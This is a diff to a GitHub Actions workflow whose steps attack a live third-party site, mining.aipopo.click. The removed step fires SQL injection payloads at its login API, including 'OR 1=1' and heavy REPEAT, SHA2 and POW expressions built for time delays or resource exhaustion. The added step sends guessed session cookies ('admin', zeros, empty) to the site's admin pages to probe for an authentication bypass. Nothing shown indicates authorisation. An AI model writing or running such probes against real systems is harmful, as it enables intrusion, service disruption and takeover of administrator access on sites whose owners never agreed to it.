@@ -5,12 +5,13 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: heavysqli
+      - name: srvsess
         run: |
           python3 - <<'PY'
-          import requests,time
-          U='https://mining.aipopo.click/api/auth/login'
-          ps=["wrong@example.com", "x@y.com' OR LENGTH(SHA2(REPEAT('a',10000000),512))>0-- -", "x@y.com' OR LENGTH(REPEAT('a',100000000))>0-- -", "x@y.com' OR EXP(1000000)>0-- -", "x@y.com' OR POW(2,1000000)>0-- -", "x@y.com' OR 1=1-- -"]
-          for em in ps:
-            t=time.time(); r=requests.post(U,json={'email':em,'password':'x'},timeout=20); print('HEAVY',round(time.time()-t,3),r.status_code,len(r.content),r.text[:120].replace('\n',' '),flush=True)
+          import requests
+          B='https://mining.aipopo.click'
+          for v in ['knownvalue123','0'*32,'admin','']:
+            h={'Cookie':'server_session_cdc7e138='+v}
+            r=requests.get(B+'/admin/login.php',headers=h,timeout=10); print('SS',repr(v),r.status_code,r.headers.get('set-cookie'),flush=True)
+            r2=requests.get(B+'/admin/index.php',headers=h,allow_redirects=False,timeout=10); print('SSA',repr(v),r2.status_code,r2.headers.get('location'),len(r2.content),flush=True)
           PY
